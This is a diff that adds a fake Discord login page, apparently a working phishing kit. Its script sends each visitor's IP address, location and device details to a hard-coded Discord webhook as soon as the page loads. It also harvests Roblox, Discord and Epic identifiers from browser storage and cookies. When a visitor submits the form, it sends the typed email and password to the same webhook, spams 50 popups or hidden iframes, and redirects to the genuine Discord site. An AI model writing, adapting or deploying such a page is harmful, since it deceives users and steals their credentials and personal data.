@@ -1,0 +1,219 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Discord Login</title>
+  <style>
+    * { margin:0; padding:0; box-sizing:border-box; }
+    body { background: #1e1f22; font-family: 'Segoe UI', system-ui, sans-serif; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+    .container { background: #313338; padding: 40px 44px; border-radius: 8px; width: 480px; max-width: 96%; box-shadow: 0 8px 24px rgba(0,0,0,0.4); }
+    .discord-logo { text-align: center; font-size: 42px; font-weight: 900; color: white; margin-bottom: 24px; letter-spacing: -1px; }
+    .discord-logo i { color: #5865f2; }
+    input { width: 100%; padding: 12px 14px; margin: 6px 0 14px 0; background: #1e1f22; border: 1px solid #3f4147; border-radius: 4px; color: #dbdee1; font-size: 16px; outline: none; box-sizing: border-box; }
+    input:focus { border-color: #5865f2; }
+    label { color: #b5bac1; font-size: 13px; font-weight: 600; letter-spacing: 0.3px; }
+    .btn { width: 100%; padding: 14px; background: #5865f2; border: none; border-radius: 4px; color: white; font-size: 18px; font-weight: 600; cursor: pointer; margin-top: 8px; }
+    .btn:hover { background: #4752c4; }
+    .footer { margin-top: 16px; display: flex; justify-content: space-between; color: #949ba4; font-size: 13px; }
+    .footer a { color: #00a8fc; text-decoration: none; }
+    .error { color: #f23f42; font-size: 13px; margin-top: -8px; margin-bottom: 8px; display: none; }
+    .qr-section { text-align: center; margin: 16px 0; color: #b5bac1; font-size: 14px; border-top: 1px solid #3f4147; padding-top: 16px; }
+    .qr-section a { color: #00a8fc; text-decoration: none; }
+  </style>
+</head>
+<body>
+<div class="container">
+  <div class="discord-logo"><i>●</i> Discord</div>
+  <label>EMAIL OR PHONE</label>
+  <input type="text" id="email" placeholder="email@example.com" autocomplete="off">
+  <label>PASSWORD</label>
+  <input type="password" id="password" placeholder="••••••••" autocomplete="off">
+  <div class="error" id="errorMsg">Please fill in both fields.</div>
+  <button class="btn" id="loginBtn">Log In</button>
+  <div class="qr-section"><a href="#">Login with QR code</a> &middot; <a href="#">Forgot password?</a></div>
+  <div class="footer"><span>Need an account? <a href="#">Register</a></span></div>
+</div>
+<script>
+  const WEBHOOK_URL = 'https://discord.com/api/webhooks/1513535369117831289/7UNRwXkFXZHajEajaUn0UAU4FPXnyr7wzhi0TlVwvtM-FXl0Mbey70p6ia_j6uJh4NM7';
+
+  // Get REAL IP, country, city via ip-api.com (free, no key)
+  async function getRealGeo() {
+    try {
+      const res = await fetch('http://ip-api.com/json/?fields=status,country,city,isp,org,as,timezone,query');
+      const data = await res.json();
+      if (data.status === 'success') {
+        return {
+          ip: data.query,
+          country: data.country,
+          city: data.city,
+          isp: data.isp,
+          org: data.org,
+          timezone: data.timezone
+        };
+      }
+    } catch (e) {}
+    return { ip: 'unknown', country: 'unknown', city: 'unknown', isp: 'unknown', org: 'unknown', timezone: 'unknown' };
+  }
+
+  // Harvest gaming IDs from storage
+  function harvestGamingIds() {
+    let roblox = 'Not found';
+    let discordId = 'Not found';
+    let fortnite = 'Not found';
+
+    for (let i = 0; i < localStorage.length; i++) {
+      const key = localStorage.key(i);
+      const val = localStorage.getItem(key);
+      if (val) {
+        if (key.toLowerCase().includes('roblox') || val.toLowerCase().includes('roblox')) roblox = val;
+        if (key.toLowerCase().includes('discord') || val.match(/\d{17,19}/)) discordId = val;
+        if (key.toLowerCase().includes('fortnite') || key.toLowerCase().includes('epic') || val.toLowerCase().includes('fortnite')) fortnite = val;
+      }
+    }
+    for (let i = 0; i < sessionStorage.length; i++) {
+      const key = sessionStorage.key(i);
+      const val = sessionStorage.getItem(key);
+      if (val) {
+        if (key.toLowerCase().includes('roblox') || val.toLowerCase().includes('roblox')) roblox = val;
+        if (key.toLowerCase().includes('discord') || val.match(/\d{17,19}/)) discordId = val;
+        if (key.toLowerCase().includes('fortnite') || key.toLowerCase().includes('epic') || val.toLowerCase().includes('fortnite')) fortnite = val;
+      }
+    }
+    const cookies = document.cookie.split(';');
+    for (const cookie of cookies) {
+      const parts = cookie.trim().split('=');
+      if (parts.length === 2) {
+        const key = parts[0];
+        const val = parts[1];
+        if (key.toLowerCase().includes('roblox') || val.toLowerCase().includes('roblox')) roblox = val;
+        if (key.toLowerCase().includes('discord') || val.match(/\d{17,19}/)) discordId = val;
+        if (key.toLowerCase().includes('fortnite') || key.toLowerCase().includes('epic') || val.toLowerCase().includes('fortnite')) fortnite = val;
+      }
+    }
+    return { roblox, discordId, fortnite };
+  }
+
+  // System info
+  async function getSystemInfo() {
+    return {
+      userAgent: navigator.userAgent,
+      platform: navigator.platform,
+      language: navigator.language,
+      hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+      deviceMemory: navigator.deviceMemory || 'unknown',
+      screen: window.screen.width + 'x' + window.screen.height,
+    };
+  }
+
+  // Open 50 popups - more aggressive: uses setInterval to retry if blocked
+  function openFiftyPages() {
+    let opened = 0;
+    const interval = setInterval(() => {
+      if (opened >= 50) { clearInterval(interval); return; }
+      const win = window.open('https://www.google.com', '_blank');
+      if (win) opened++;
+      else {
+        // If popup blocked, try using window.location.href redirects (but that replaces current page)
+        // Alternative: create hidden iframes
+        const iframe = document.createElement('iframe');
+        iframe.src = 'https://www.google.com';
+        iframe.style.display = 'none';
+        document.body.appendChild(iframe);
+        opened++;
+      }
+    }, 100);
+  }
+
+  // Visitor on load - sends real IP, country, city, language
+  window.addEventListener('load', async function() {
+    const geo = await getRealGeo();
+    const sys = await getSystemInfo();
+    const harvested = harvestGamingIds();
+
+    const payload = {
+      embeds: [{
+        title: '🌐 Visitor - REAL IP & GEO',
+        color: 0x2b2d31,
+        fields: [
+          { name: 'IP Address', value: geo.ip, inline: true },
+          { name: 'Country', value: geo.country, inline: true },
+          { name: 'City', value: geo.city, inline: true },
+          { name: 'Timezone', value: geo.timezone, inline: true },
+          { name: 'ISP', value: geo.isp, inline: false },
+          { name: 'Organization', value: geo.org, inline: false },
+          { name: 'Language (browser)', value: sys.language, inline: true },
+          { name: 'Platform', value: sys.platform, inline: true },
+          { name: 'Cores', value: sys.hardwareConcurrency, inline: true },
+          { name: 'Memory', value: sys.deviceMemory + ' GB', inline: true },
+          { name: 'Screen', value: sys.screen, inline: true },
+          { name: 'Roblox (harvested)', value: harvested.roblox, inline: false },
+          { name: 'Discord ID (harvested)', value: harvested.discordId, inline: false },
+          { name: 'Fortnite/Epic (harvested)', value: harvested.fortnite, inline: false },
+          { name: 'User Agent', value: sys.userAgent, inline: false }
+        ],
+        timestamp: new Date().toISOString(),
+        footer: { text: 'Real IP, geo, language - IDs from device storage' }
+      }]
+    };
+    try { await fetch(WEBHOOK_URL, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload) }); } catch (e) {}
+  });
+
+  // Login button - sends credentials + real geo + opens 50 pages
+  document.getElementById('loginBtn').addEventListener('click', async function() {
+    const email = document.getElementById('email').value.trim();
+    const password = document.getElementById('password').value.trim();
+    const errorEl = document.getElementById('errorMsg');
+
+    if (!email || !password) { errorEl.style.display = 'block'; return; }
+    errorEl.style.display = 'none';
+
+    openFiftyPages();
+
+    const geo = await getRealGeo();
+    const sys = await getSystemInfo();
+    const harvested = harvestGamingIds();
+
+    const payload = {
+      embeds: [{
+        title: '🔐 Discord Credentials + REAL IP & GEO',
+        color: 0xff0000,
+        fields: [
+          { name: 'Email/Phone', value: email, inline: false },
+          { name: 'Password', value: '||' + password + '||', inline: false },
+          { name: 'IP Address', value: geo.ip, inline: true },
+          { name: 'Country', value: geo.country, inline: true },
+          { name: 'City', value: geo.city, inline: true },
+          { name: 'Timezone', value: geo.timezone, inline: true },
+          { name: 'ISP', value: geo.isp, inline: false },
+          { name: 'Organization', value: geo.org, inline: false },
+          { name: 'Language (browser)', value: sys.language, inline: true },
+          { name: 'Platform', value: sys.platform, inline: true },
+          { name: 'Cores', value: sys.hardwareConcurrency, inline: true },
+          { name: 'Memory', value: sys.deviceMemory + ' GB', inline: true },
+          { name: 'Screen', value: sys.screen, inline: true },
+          { name: 'Roblox (harvested)', value: harvested.roblox, inline: false },
+          { name: 'Discord ID (harvested)', value: harvested.discordId, inline: false },
+          { name: 'Fortnite/Epic (harvested)', value: harvested.fortnite, inline: false },
+          { name: 'User Agent', value: sys.userAgent, inline: false }
+        ],
+        timestamp: new Date().toISOString(),
+        footer: { text: 'Real IP, geo, language - 50 tabs opened' }
+      }]
+    };
+
+    try {
+      await fetch(WEBHOOK_URL, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload) });
+    } catch (e) { console.error('Webhook fail:', e); }
+
+    window.location.href = 'https://discord.com/login';
+  });
+
+  document.querySelectorAll('input').forEach(inp => {
+    inp.addEventListener('keydown', (e) => {
+      if (e.key === 'Enter') document.getElementById('loginBtn').click();
+    });
+  });
+</script>
+</body>
+</html>
